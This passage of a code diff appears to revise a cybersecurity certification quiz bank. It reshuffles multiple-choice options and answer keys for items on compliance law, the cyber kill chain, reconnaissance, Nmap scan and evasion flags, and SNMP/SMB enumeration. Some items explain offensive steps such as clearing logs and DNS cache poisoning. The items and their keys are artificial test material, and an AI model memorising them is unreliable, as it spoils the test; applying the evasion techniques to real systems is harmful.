+      "Sarbanes-Oxley Act (SOX)",
+      "General Data Protection Regulation (GDPR)",
+      "Health Insurance Portability and Accountability Act (HIPAA)",
+      "Payment Card Industry Data Security Standard (PCI DSS)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "GDPR mandates user consent, data minimization, privacy by design, the right to erasure ('right to be forgotten'), and requires organizations to report personal data breaches to regulatory authorities within 72 hours of becoming aware of the incident.",
+     "id_options": [
       "General Data Protection Regulation (GDPR)",
       "Data minimization",
       "Digital Millennium Copyright Act",
       "PCI DSS"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "GDPR mandates user consent, data minimization, privacy by design, the right to erasure ('right to be forgotten'), and requires organizations to report personal data breaches to regulatory authorities within 72 hours of becoming aware of the incident."
+     ]
     },
     {
      "number": 82,
@@ -1261,14 +1453,20 @@ window.DESCRIPTION_SOURCE = {
       "What United States federal legislation protects the privacy and confidentiality of patient Protected Health Information (PHI) stored by healthcare providers and insurers?"
      ],
      "options": [
+      "Federal Information Security Management Act (FISMA)",
+      "Health Insurance Portability and Accountability Act (HIPAA)",
+      "Gramm-Leach-Bliley Act (GLBA)",
+      "Sarbanes-Oxley Act (SOX)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "HIPAA mandates administrative, physical, and technical safeguards (the Security Rule) and confidentiality standards (the Privacy Rule). Violations involving compromised unencrypted medical databases carry severe federal civil and criminal penalties.",
+     "id_options": [
       "GDPR (General Data Protection Regulation)",
       "Digital Millennium Copyright Act",
       "Health Insurance Portability and Accountability Act (HIPAA)",
       "Computer Fraud and Abuse Act (CFAA)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "HIPAA mandates administrative, physical, and technical safeguards (the Security Rule) and confidentiality standards (the Privacy Rule). Violations involving compromised unencrypted medical databases carry severe federal civil and criminal penalties."
+     ]
     },
     {
      "number": 83,
@@ -1277,14 +1475,20 @@ window.DESCRIPTION_SOURCE = {
       "What proprietary security standard developed by major credit card companies establishes 12 mandatory technical requirements for any organization that stores, processes, or transmits cardholder data?"
      ],
      "options": [
+      "Control Objectives for Information Technology (COBIT)",
+      "Payment Card Industry Data Security Standard (PCI DSS)",
+      "General Data Protection Regulation (GDPR)",
+      "ISO/IEC 27001 Information Security Standard"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "PCI DSS requires organizations handling credit card numbers to build and maintain secure networks (firewalls), protect cardholder data (encryption in transit and at rest), maintain vulnerability management programs, enforce strict access controls, and perform regular penetration testing.",
+     "id_options": [
       "Sarbanes-Oxley Act (SOX / Public Company Accounting Reform)",
       "A method or pathway used by an attacker to gain unauthorized access to a system",
       "Hash-based Message Authentication Code (HMAC / RFC 2104)",
       "Payment Card Industry Data Security Standard (PCI DSS)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "PCI DSS requires organizations handling credit card numbers to build and maintain secure networks (firewalls), protect cardholder data (encryption in transit and at rest), maintain vulnerability management programs, enforce strict access controls, and perform regular penetration testing."
+     ]
     },
     {
      "number": 84,
@@ -1293,14 +1497,20 @@ window.DESCRIPTION_SOURCE = {
       "What United States legislation passed in 2002 mandates strict internal financial auditing, corporate governance, and digital record retention controls to protect investors from accounting fraud?"
      ],
      "options": [
+      "Federal Information Security Management Act (FISMA)",
+      "Sarbanes-Oxley Act (SOX / Public Company Accounting Reform)",
+      "Gramm-Leach-Bliley Act (GLBA / Financial Modernization)",
+      "Digital Millennium Copyright Act (DMCA)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "SOX Section 404 mandates that publicly traded companies establish and audit internal controls over financial reporting. IT departments must implement strict access controls, audit logging, and data integrity safeguards over all accounting software systems.",
+     "id_options": [
       "Payment Card Industry Data Security Standard (PCI DSS)",
       "A method or pathway used by an attacker to gain unauthorized access to a system",
       "Hash-based Message Authentication Code (HMAC / RFC 2104)",
       "Sarbanes-Oxley Act (SOX / Public Company Accounting Reform)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "SOX Section 404 mandates that publicly traded companies establish and audit internal controls over financial reporting. IT departments must implement strict access controls, audit logging, and data integrity safeguards over all accounting software systems."
+     ]
     }
    ]
   },
@@ -1504,14 +1714,20 @@ window.DESCRIPTION_SOURCE = {
       "Which category of IoC represents static, discrete data elements such as a single SHA-256 hash string or an IP address?"
      ],
      "options": [
-      "Indicator of Compromise",
-      "Techniques",
-      "Actions on objectives",
+      "Composite IoC",
+      "Behavioral IoC",
+      "Computed IoC",
       "Atomic IoC"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Atomic IoCs are single, discrete data points (IP address, domain, hash) that cannot be broken down further."
+     "note": "Atomic IoCs are single, discrete data points (IP address, domain, hash) that cannot be broken down further.",
+     "id_options": [
+      "Indicator of Compromise",
+      "Techniques",
+      "Actions on objectives",
+      "Atomic IoC"
+     ]
     },
     {
      "number": 14,
@@ -1520,14 +1736,20 @@ window.DESCRIPTION_SOURCE = {
       "Which framework organizes real-world threat actor behaviors into Tactics, Techniques, and Procedures (TTPs) across an interactive matrix grid?"
      ],
      "options": [
+      "NIST Cybersecurity Framework",
+      "Lockheed Martin Cyber Kill Chain",
+      "MITRE ATT&CK Framework",
+      "Diamond Model of Intrusion Analysis"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The MITRE ATT&CK Framework organizes real-world threat actor TTPs into a comprehensive matrix categorized by tactical goals.",
+     "id_options": [
       "Actions on objectives",
       "Reconnaissance",
       "Delivery",
       "MITRE ATT&CK Framework"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The MITRE ATT&CK Framework organizes real-world threat actor TTPs into a comprehensive matrix categorized by tactical goals."
+     ]
     },
     {
      "number": 15,
@@ -1536,14 +1758,20 @@ window.DESCRIPTION_SOURCE = {
       "At what stage of the cyber kill chain theory model does data exfiltration occur?"
      ],
      "options": [
+      "Actions on objectives",
+      "Installation",
+      "Command and control",
+      "Delivery"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The adversary controls the victim’s system from a remote location and finally accomplishes their intended goals. The adversary gains access to confidential data, disrupts the services or network, or destroys the operational capability of the target by gaining access to its network and compromising more systems. Also, the adversary may use this as a launching point to perform other attacks.",
+     "id_options": [
       "Reconnaissance",
       "Suspicious IP address",
       "Delivery",
       "Actions on objectives"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The adversary controls the victim’s system from a remote location and finally accomplishes their intended goals. The adversary gains access to confidential data, disrupts the services or network, or destroys the operational capability of the target by gaining access to its network and compromising more systems. Also, the adversary may use this as a launching point to perform other attacks."
+     ]
     },
     {
      "number": 16,
@@ -1687,14 +1915,20 @@ window.DESCRIPTION_SOURCE = {
       "What hacker category describes an individual who breaks into systems without prior authorization, but discloses vulnerabilities to the owner without malicious intent to destroy systems?"
      ],
      "options": [
+      "White Hat Hacker",
+      "Black Hat Hacker",
+      "Script Kiddie",
+      "Grey Hat Hacker"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Grey Hat Hackers operate in a legal grey area—discovering flaws without authorization, but disclosing them without malicious intent.",
+     "id_options": [
       "Grey Hat Hacker",
       "Script kiddie",
       "State-sponsored hackers",
       "Bug bounty program"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Grey Hat Hackers operate in a legal grey area—discovering flaws without authorization, but disclosing them without malicious intent."
+     ]
     },
     {
      "number": 26,
@@ -1703,14 +1937,20 @@ window.DESCRIPTION_SOURCE = {
       "Which among the following is the best example of the hacking concept called \"clearing tracks\"?"
      ],
      "options": [
+      "During a cyberattack, a hacker injects a rootkit into a server.",
+      "During a cyberattack, a hacker corrupts the event logs on all machines.",
+      "After a system is breached, a hacker creates a backdoor account.",
+      "An attacker gains access to a server through an exploitable vulnerability."
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Clearing Track: An intelligent hacker always clears all evidence so that in the later point of time, no one will find any traces leading to him. This involves modifying/corrupting/deleting the values of Logs, modifying registry values and uninstalling all applications he used and deleting all folders he created.",
+     "id_options": [
       "During a cyberattack, a hacker corrupts the event logs on all machines.",
       "The attacker makes a request to the DNS resolver.",
       "To provide a structured approach to conducting security assessments",
       "Identifying attackers based on observed tactics, techniques, and procedures"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Clearing Track: An intelligent hacker always clears all evidence so that in the later point of time, no one will find any traces leading to him. This involves modifying/corrupting/deleting the values of Logs, modifying registry values and uninstalling all applications he used and deleting all folders he created."
+     ]
     },
     {
      "number": 27,
@@ -1719,14 +1959,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the first step for a hacker conducting a DNS cache poisoning (DNS spoofing) attack against an organization?"
      ],
      "options": [
+      "The attacker forges a reply from the DNS resolver.",
+      "The attacker uses TCP to poison the DNS resolver.",
+      "The attacker queries a nameserver using the DNS resolver's address.",
+      "The attacker makes a request to the DNS resolver."
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "This is the first step of DNS cache poisoning: the attacker asks the resolver for a name, so the resolver queries the real server. The attacker then sends a forged reply first, and the false address is cached.",
+     "id_options": [
       "DNS Zone Transfer (AXFR query over TCP port 53)",
       "The attacker makes a request to the DNS resolver.",
       "During a cyberattack, a hacker corrupts the event logs on all machines.",
       "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "This is the first step of DNS cache poisoning: the attacker asks the resolver for a name, so the resolver queries the real server. The attacker then sends a forged reply first, and the false address is cached."
+     ]
     },
     {
      "number": 28,
@@ -1735,14 +1981,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the common name for a vulnerability disclosure program opened by companies in platforms such as HackerOne?"
      ],
      "options": [
+      "Vulnerability hunting program",
+      "White-hat hacking program",
+      "Ethical hacking program",
+      "Bug bounty program"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "A bug bounty program invites outside researchers to report security flaws and pays them a reward, within published rules.",
+     "id_options": [
       "Script kiddie",
       "Grey Hat Hacker",
       "Bug bounty program",
       "Industrial spies"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "A bug bounty program invites outside researchers to report security flaws and pays them a reward, within published rules."
+     ]
     },
     {
      "number": 29,
@@ -2252,14 +2504,20 @@ window.DESCRIPTION_SOURCE = {
       "Which phase of ethical hacking involves scanning ports, grabbing service banners, and enumerating subdomains?"
      ],
      "options": [
+      "Phase 1: Reconnaissance",
+      "Phase 2: Scanning & Enumeration",
+      "Phase 3: Gaining Access",
+      "Phase 4: Maintaining Access"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Phase 2: Scanning & Enumeration directly probes networks for open ports, running services, and live hosts.",
+     "id_options": [
       "Performing content enumeration using a wordlist",
       "TCP SYN Stealth Scan (nmap -sS)",
       "Phase 2: Scanning & Enumeration",
       "theHarvester"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Phase 2: Scanning & Enumeration directly probes networks for open ports, running services, and live hosts."
+     ]
     },
     {
      "number": 63,
@@ -2269,13 +2527,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "ARIN (American Registry for Internet Numbers)",
-      "Maltego",
-      "Robots.txt",
-      "related:"
+      "RIPE NCC (Reseaux IP Europeens)",
+      "AFRINIC (African Network Information Centre)",
+      "APNIC (Asia-Pacific Network Information Centre)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "ARIN (American Registry for Internet Numbers) manages IP address space allocation across the United States, Canada, and parts of the Caribbean."
+     "note": "ARIN (American Registry for Internet Numbers) manages IP address space allocation across the United States, Canada, and parts of the Caribbean.",
+     "id_options": [
+      "ARIN (American Registry for Internet Numbers)",
+      "Maltego",
+      "Robots.txt",
+      "related:"
+     ]
     },
     {
      "number": 64,
@@ -2284,14 +2548,20 @@ window.DESCRIPTION_SOURCE = {
       "What search operator restricts Google search results strictly to a specific domain name?"
      ],
      "options": [
+      "related:",
+      "site:",
+      "intitle:",
+      "inurl:"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The site: operator restricts search queries to a designated domain (e.g., site:target.com).",
+     "id_options": [
       "PSH (Push)",
       "hping3 -1 192.168.1.x",
       "Checking if the remote host is alive",
       "site:"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The site: operator restricts search queries to a designated domain (e.g., site:target.com)."
+     ]
     },
     {
      "number": 65,
@@ -2300,14 +2570,20 @@ window.DESCRIPTION_SOURCE = {
       "Which DNS record type maps an IP address back to a domain name (Reverse DNS Lookup)?"
      ],
      "options": [
-      "Maltego",
-      "TCP SYN Stealth Scan (nmap -sS)",
-      "<1C>",
+      "A Record",
+      "CNAME Record",
+      "SOA Record",
       "PTR Record"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "PTR (Pointer) records resolve IP addresses to domain hostnames during reverse DNS lookups."
+     "note": "PTR (Pointer) records resolve IP addresses to domain hostnames during reverse DNS lookups.",
+     "id_options": [
+      "Maltego",
+      "TCP SYN Stealth Scan (nmap -sS)",
+      "<1C>",
+      "PTR Record"
+     ]
     },
     {
      "number": 66,
@@ -2316,14 +2592,20 @@ window.DESCRIPTION_SOURCE = {
       "What search operator finds web pages containing specific strings within the page body text?"
      ],
      "options": [
+      "filetype:",
+      "intext:",
+      "intitle:",
+      "inurl:"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The intext: operator forces Google to return web pages containing the specified term within the body text.",
+     "id_options": [
       "DomainTools",
       "intext:",
       "MegaPing",
       "related:"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The intext: operator forces Google to return web pages containing the specified term within the body text."
+     ]
     },
     {
      "number": 67,
@@ -2332,14 +2614,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Nmap scan mode executes a completely blind port scan by spoofing an idle third-party host's IP address and analyzing IP ID sequence numbers?"
      ],
      "options": [
+      "SCTP INIT Scan (-sY)",
+      "FTP Bounce Scan (-b)",
+      "Idle / Zombie Scan (-sI)",
+      "TCP Window Scan (-sW)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The Idle Scan (-sI) is an advanced blind scan technique that utilizes an idle third-party host (\"zombie\") and monitors IP ID increments to infer port states without sending a single packet with the attacker's real IP address.",
+     "id_options": [
       "Phase 2: Scanning & Enumeration",
       "Idle / Zombie Scan (-sI)",
       "Honeypot / Deception System",
       "Tracerouting"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The Idle Scan (-sI) is an advanced blind scan technique that utilizes an idle third-party host (\"zombie\") and monitors IP ID increments to infer port states without sending a single packet with the attacker's real IP address."
+     ]
     },
     {
      "number": 68,
@@ -2348,14 +2636,20 @@ window.DESCRIPTION_SOURCE = {
       "What response will a closed port return when probed with an Nmap Null Scan (nmap -sN) on an RFC 793 compliant system?"
      ],
      "options": [
+      "No response at all",
+      "TCP RST packet",
+      "TCP SYN/ACK packet",
+      "ICMP Echo Reply"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Per RFC 793, any TCP packet sent to a closed port without the SYN, ACK, or RST bits set will cause the closed port to respond with a TCP RST packet.",
+     "id_options": [
       "EXPN",
       "Passive reconnaissance",
       "TCP RST packet",
       "enum4linux (or enum4linux-ng)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Per RFC 793, any TCP packet sent to a closed port without the SYN, ACK, or RST bits set will cause the closed port to respond with a TCP RST packet."
+     ]
     },
     {
      "number": 69,
@@ -2364,14 +2658,20 @@ window.DESCRIPTION_SOURCE = {
       "Which high-speed network scanner is designed to scan the entire public Internet in under 6 minutes by transmitting up to 10 million packets per second?"
      ],
      "options": [
+      "Nmap",
+      "Masscan",
+      "Angry IP Scanner",
+      "Hping3"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Masscan is an ultra-fast internet-scale port scanner capable of transmitting up to 10 million packets per second using an asynchronous custom TCP/IP stack.",
+     "id_options": [
       "MegaPing",
       "related:",
       "SYN",
       "Masscan"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Masscan is an ultra-fast internet-scale port scanner capable of transmitting up to 10 million packets per second using an asynchronous custom TCP/IP stack."
+     ]
     },
     {
      "number": 70,
@@ -2380,14 +2680,20 @@ window.DESCRIPTION_SOURCE = {
       "What TCP control flag is set in a packet to demand that queued data be pushed immediately to the receiving application layer without buffering?"
      ],
      "options": [
+      "URG (Urgent)",
+      "ACK (Acknowledge)",
+      "SYN (Synchronize)",
+      "PSH (Push)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The PSH (Push) flag informs the receiving TCP stack to push data directly to the receiving application without waiting for buffers to fill.",
+     "id_options": [
       "PSH (Push)",
       "--spoof-mac",
       "intext:",
       "--data-length"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "The PSH (Push) flag informs the receiving TCP stack to push data directly to the receiving application without waiting for buffers to fill."
+     ]
     },
     {
      "number": 71,
@@ -2396,14 +2702,20 @@ window.DESCRIPTION_SOURCE = {
       "What defensive technology deploys decoy IP addresses or fake vulnerable services to lure attackers, detect scanning probes, and record malicious activities?"
      ],
      "options": [
+      "Honeypot / Deception System",
+      "Virtual Private Network",
+      "Network Access Control",
+      "Web Application Firewall"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Honeypots (such as Dionaea or Honeyd) are security deception systems designed to lure attackers away from production assets, detect unauthorized scanning, and capture exploit payloads.",
+     "id_options": [
       "SNMP v3",
       "[related:]",
       "Honeypot / Deception System",
       "site:"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Honeypots (such as Dionaea or Honeyd) are security deception systems designed to lure attackers away from production assets, detect unauthorized scanning, and capture exploit payloads."
+     ]
     },
     {
      "number": 72,
@@ -2412,14 +2724,20 @@ window.DESCRIPTION_SOURCE = {
       "What Nmap parameter enables OS detection, service version detection, script scanning, and traceroute simultaneously?"
      ],
      "options": [
+      "-A (Aggressive Scan)",
+      "-sC (Default Script Scan)",
+      "-sV (Version Scan)",
+      "-O (OS Detection)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The -A flag enables aggressive scanning options in Nmap: OS detection (-O), version scanning (-sV), script scanning (-sC), and traceroute (--traceroute).",
+     "id_options": [
       "--data-length",
       "Checking if the remote host is alive",
       "Active reconnaissance",
       "-A (Aggressive Scan)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The -A flag enables aggressive scanning options in Nmap: OS detection (-O), version scanning (-sV), script scanning (-sC), and traceroute (--traceroute)."
+     ]
     },
     {
      "number": 73,
@@ -2428,14 +2746,20 @@ window.DESCRIPTION_SOURCE = {
       "What custom Hping3 command performs an ICMP ping sweep against an IP range?"
      ],
      "options": [
+      "hping3 -1 192.168.1.x",
+      "hping3 -2 192.168.1.x",
+      "hping3 -8 192.168.1.x",
+      "hping3 -S 192.168.1.x"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "-1 (or --icmp) sets Hping3 to ICMP mode, sending ICMP Echo Requests for ping sweeps.",
+     "id_options": [
       "public",
       "-r",
       "hping3 -1 192.168.1.x",
       "MegaPing"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "-1 (or --icmp) sets Hping3 to ICMP mode, sending ICMP Echo Requests for ping sweeps."
+     ]
     },
     {
      "number": 74,
@@ -2444,14 +2768,20 @@ window.DESCRIPTION_SOURCE = {
       "What packet response is returned by a closed port when targeted with a TCP FIN Scan (nmap -sF) on an RFC 793 system?"
      ],
      "options": [
+      "TCP RST packet",
+      "TCP SYN/ACK packet",
+      "No response at all",
+      "TCP FIN/ACK packet"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "RFC 793 specifies that a closed port must return a TCP RST packet in response to an unexpected FIN packet.",
+     "id_options": [
       "Maltego",
       "PSH (Push)",
       "Honeypot / Deception System",
       "TCP RST packet"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "RFC 793 specifies that a closed port must return a TCP RST packet in response to an unexpected FIN packet."
+     ]
     },
     {
      "number": 75,
@@ -2460,14 +2790,20 @@ window.DESCRIPTION_SOURCE = {
       "What parameter option in Nmap spoofs the hardware MAC address of the scanner to bypass layer-2 MAC address filtering?"
      ],
      "options": [
+      "--source-port",
+      "--spoof-mac",
+      "-S",
+      "--decoy"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "--spoof-mac allows users to specify a spoofed MAC address (or vendor name like Apple, Cisco) for layer-2 network interface bypass.",
+     "id_options": [
       "site:",
       "Active reconnaissance",
       "TCP RST packet",
       "--spoof-mac"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "--spoof-mac allows users to specify a spoofed MAC address (or vendor name like Apple, Cisco) for layer-2 network interface bypass."
+     ]
     },
     {
      "number": 76,
@@ -2476,14 +2812,20 @@ window.DESCRIPTION_SOURCE = {
       "Which TCP control flag is set during the first step of the TCP 3-way handshake?"
      ],
      "options": [
+      "PSH",
+      "FIN",
+      "SYN",
+      "ACK"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Step 1 of the 3-way handshake sends a TCP packet with the SYN (Synchronize) flag set to initiate a session.",
+     "id_options": [
       "EXPN",
       "SNMP v3",
       "<1C>",
       "SYN"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Step 1 of the 3-way handshake sends a TCP packet with the SYN (Synchronize) flag set to initiate a session."
+     ]
     },
     {
      "number": 77,
@@ -2492,14 +2834,20 @@ window.DESCRIPTION_SOURCE = {
       "What Nmap scan option performs banner grabbing and service version determination?"
      ],
      "options": [
+      "-sn",
+      "-sS",
+      "-sU",
+      "-sV"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "-sV probes open ports to determine exact service names and software version banners.",
+     "id_options": [
       "-sV",
       "MegaPing",
       "--spoof-mac",
       "Passive reconnaissance"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "-sV probes open ports to determine exact service names and software version banners."
+     ]
     },
     {
      "number": 78,
@@ -2508,14 +2856,20 @@ window.DESCRIPTION_SOURCE = {
       "What Nmap execution parameter appends random data padding to scan packets to evade payload size inspection rules?"
      ],
      "options": [
+      "--badsum",
+      "--ttl",
+      "--mtu",
+      "--data-length"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "--data-length <number> appends random payload bytes to scan packets, altering standard packet size signatures to evade IDS detection.",
+     "id_options": [
       "--spoof-mac",
       "DomainTools",
       "--data-length",
       "Checking if the remote host is alive"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "--data-length <number> appends random payload bytes to scan packets, altering standard packet size signatures to evade IDS detection."
+     ]
     },
     {
      "number": 79,
@@ -2524,14 +2878,20 @@ window.DESCRIPTION_SOURCE = {
       "What default community string is used for unauthenticated, read-only access to SNMP v1 and v2c agents?"
      ],
      "options": [
+      "secret",
+      "public",
+      "private",
+      "admin"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "public is the universal default read-only community string for SNMP v1/v2c. private is the default read-write string.",
+     "id_options": [
       "public",
       "Maltego",
       "Tracerouting",
       "theHarvester"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "public is the universal default read-only community string for SNMP v1/v2c. private is the default read-write string."
+     ]
     },
     {
      "number": 80,
@@ -2540,14 +2900,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Windows registry setting should be configured to 2 to completely disable SMB NULL session enumeration?"
      ],
      "options": [
+      "NoLMHash",
+      "RestrictAnonymous",
+      "LmCompatibilityLevel",
+      "EnableLUA"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Setting HKLM\\System\\CurrentControlSet\\Control\\Lsa\\RestrictAnonymous to 2 completely restricts anonymous users from accessing IPC$ shares and enumerating accounts.",
+     "id_options": [
       "RestrictAnonymous",
       "filetype: (or ext:) combined with site:",
       "Tracerouting",
       "Phase 2: Scanning & Enumeration"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Setting HKLM\\System\\CurrentControlSet\\Control\\Lsa\\RestrictAnonymous to 2 completely restricts anonymous users from accessing IPC$ shares and enumerating accounts."
+     ]
     },
     {
      "number": 81,
@@ -2556,14 +2922,20 @@ window.DESCRIPTION_SOURCE = {
       "Which open-source Linux utility wraps rpcclient, net, and nmblookup to perform comprehensive automated SMB enumeration against Windows hosts?"
      ],
      "options": [
+      "LinPEAS",
+      "Responder",
+      "enum4linux",
+      "Gobuster"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "enum4linux is a dedicated tool written in Perl that automates SMB enumeration against Windows and Samba hosts.",
+     "id_options": [
       "authPriv (Authentication and Privacy)",
       "Nmap",
       "enum4linux",
       "site:"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "enum4linux is a dedicated tool written in Perl that automates SMB enumeration against Windows and Samba hosts."
+     ]
     },
     {
      "number": 82,
@@ -2572,14 +2944,20 @@ window.DESCRIPTION_SOURCE = {
       "What secure protocol version of SNMP encrypts community strings and payload traffic using AES and enforces SHA authentication?"
      ],
      "options": [
+      "SNMP v2c",
+      "SNMP v1",
+      "SNMP v2u",
+      "SNMP v3"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "SNMP v3 introduces the User-based Security Model (USM), providing cryptographic authentication (HMAC-SHA) and privacy encryption (AES).",
+     "id_options": [
       "public",
       "SNMP v3",
       "SYN",
       "theHarvester"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "SNMP v3 introduces the User-based Security Model (USM), providing cryptographic authentication (HMAC-SHA) and privacy encryption (AES)."
+     ]
     },
     {
      "number": 83,
@@ -2588,14 +2966,20 @@ window.DESCRIPTION_SOURCE = {
       "What NetBIOS suffix code indicates that a host acts as a Windows Domain Controller (<1C>)?"
      ],
      "options": [
+      "<03>",
+      "<1C>",
+      "<00>",
+      "<20>"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Suffix code <1C> registers a Domain Controller group name under NetBIOS.",
+     "id_options": [
       "<1C>",
       "SNMP v3",
       "filetype:",
       "rpcclient"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Suffix code <1C> registers a Domain Controller group name under NetBIOS."
+     ]
     },
     {
      "number": 84,
@@ -2604,14 +2988,20 @@ window.DESCRIPTION_SOURCE = {
       "What SMTP command is used to expand mailing lists and reveal all subscribed recipient email addresses?"
      ],
      "options": [
+      "EXPN",
+      "HELO",
+      "VRFY",
+      "RCPT TO"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The SMTP EXPN command expands a mailing list alias to display individual member email addresses.",
+     "id_options": [
       "filetype:",
       "RestrictAnonymous",
       "Masscan",
       "EXPN"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The SMTP EXPN command expands a mailing list alias to display individual member email addresses."
+     ]
     },
     {
      "number": 85,
@@ -2620,14 +3010,20 @@ window.DESCRIPTION_SOURCE = {
       "What port is used by default for Microsoft SMB over TCP without NetBIOS transport wrapper?"
      ],
      "options": [
-      "TCP 21",
-      "TCP 389",
-      "TCP 123",
+      "TCP 137",
+      "TCP 135",
+      "TCP 139",
       "TCP 445"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Direct SMB over TCP operates over port 445. Legacy SMB over NetBIOS operates over TCP port 139."
+     "note": "Direct SMB over TCP operates over port 445. Legacy SMB over NetBIOS operates over TCP port 139.",
+     "id_options": [
+      "TCP 21",
+      "TCP 389",
+      "TCP 123",
+      "TCP 445"
+     ]
     },
     {
      "number": 86,
@@ -2637,333 +3033,475 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "rpcclient",
-      "TCP ACK Scan (nmap -sA)",
-      "related:",
-      "filetype:"
+      "nbtstat",
+      "ldapsearch",
+      "nslookup"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "rpcclient executes MS-RPC functions like enumdomusers to dump domain user lists."
+     "note": "rpcclient executes MS-RPC functions like enumdomusers to dump domain user lists.",
+     "id_options": [
+      "rpcclient",
+      "TCP ACK Scan (nmap -sA)",
+      "related:",
+      "filetype:"
+     ]
     },
     {
      "number": 87,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "What does the –oX flag do in an Nmap scan?"
+      "What MIB OID path is queried to retrieve the host system description (sysDescr) via SNMP?"
      ],
      "options": [
-      "hping3 (hping3 -S -p 80 -c 5 target_ip)",
-      "Output the results in XML format to a file",
-      "Idle / Zombie Scan (nmap -sI zombie_ip target_ip)",
-      "DNS Zone Transfer (AXFR query over TCP port 53)"
+      "1.3.6.1.2.1.2.2",
+      "1.3.6.1.2.1.1.1",
+      "1.3.6.1.2.1.1.5",
+      "1.3.6.1.4.1.77.1.2.25"
      ],
      "correct_index": 1,
      "origin": "description",
-     "note": "The Nmap option -oX saves the scan results to a file in XML format."
+     "note": "The OID 1.3.6.1.2.1.1.1 points to sysDescr in the MIB-II tree."
     },
     {
      "number": 88,
      "category": "Reconnaissance and Ethical Hacking Tools",
      "stem": [
-      "In the Common Vulnerability Scoring System (CVSS) v3.1 severity ratings, what range does medium vulnerability fall in?"
+      "What does the –oX flag do in an Nmap scan?"
      ],
      "options": [
-      "4.0-6.9",
-      "7.0 to 8.9",
-      "0.1 to 3.9",
-      "9.0 to 10.0"
+      "Output the results in XML format to a file",
+      "Output the results in truncated normal format to the screen",
+      "Output the results in grepable format to a file",
+      "Run an Xmas scan and ignore filtered ports"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "In CVSS v3, Medium severity is 4.0 to 6.9. Low is 0.1 to 3.9, High is 7.0 to 8.9 and Critical is 9.0 to 10.0."
+     "note": "The Nmap option -oX saves the scan results to a file in XML format.",
